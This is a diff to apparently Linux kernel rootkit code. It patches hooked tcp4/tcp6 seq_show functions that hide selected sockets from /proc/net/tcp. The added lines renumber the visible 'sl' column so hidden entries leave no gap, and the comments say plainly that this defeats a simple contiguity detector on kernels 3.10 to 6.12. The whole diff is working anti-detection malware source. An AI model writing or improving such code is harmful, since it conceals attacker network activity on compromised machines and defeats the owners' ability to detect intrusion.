@@ -191,9 +191,23 @@ static notrace asmlinkage long hooked_tcp4_seq_show(struct seq_file *seq, void *
     if (unlikely(!sk || (unsigned long)sk < PAGE_SIZE))
         return orig_tcp4_seq_show(seq, v);
     
-    if (should_hide_sock(sk))
+    if (should_hide_sock(sk)) {
+        /* tcp4_seq_show prints st->num as the sl column; the iterator
+         * (listening_get_next/established_get_next) already incremented it
+         * for this (hidden) entry. Decrement so the next visible entry
+         * keeps the sl sequence contiguous -- a 0,1,2,4 gap is a one-liner
+         * detector (awk contiguity check). tcp_iter_state is public in
+         * <net/tcp.h> on every supported kernel (3.10..6.12). The
+         * decrement persists across seq_read_iter refills and is
+         * re-baselined by tcp_seek_last_pos's orig_num restore, so lseek
+         * and multi-read() walks stay consistent. */
+        struct tcp_iter_state *st = seq->private;
+
+        if (st && st->num > 0)
+            st->num--;
         return 0;
-    
+    }
+
     return orig_tcp4_seq_show(seq, v);
 }
 
@@ -207,9 +221,18 @@ static notrace asmlinkage long hooked_tcp6_seq_show(struct seq_file *seq, void *
     if (unlikely(!sk || (unsigned long)sk < PAGE_SIZE))
         return orig_tcp6_seq_show(seq, v);
     
-    if (should_hide_sock(sk))
+    if (should_hide_sock(sk)) {
+        /* tcp6_seq_ops shares tcp_seq_start/next/stop with tcp4
+         * (tcp_ipv6.c only swaps ->show), so seq->private is the same
+         * struct tcp_iter_state and the sl renumbering above applies
+         * identically. */
+        struct tcp_iter_state *st = seq->private;
+
+        if (st && st->num > 0)
+            st->num--;
         return 0;
-    
+    }
+
     return orig_tcp6_seq_show(seq, v);
 }
 
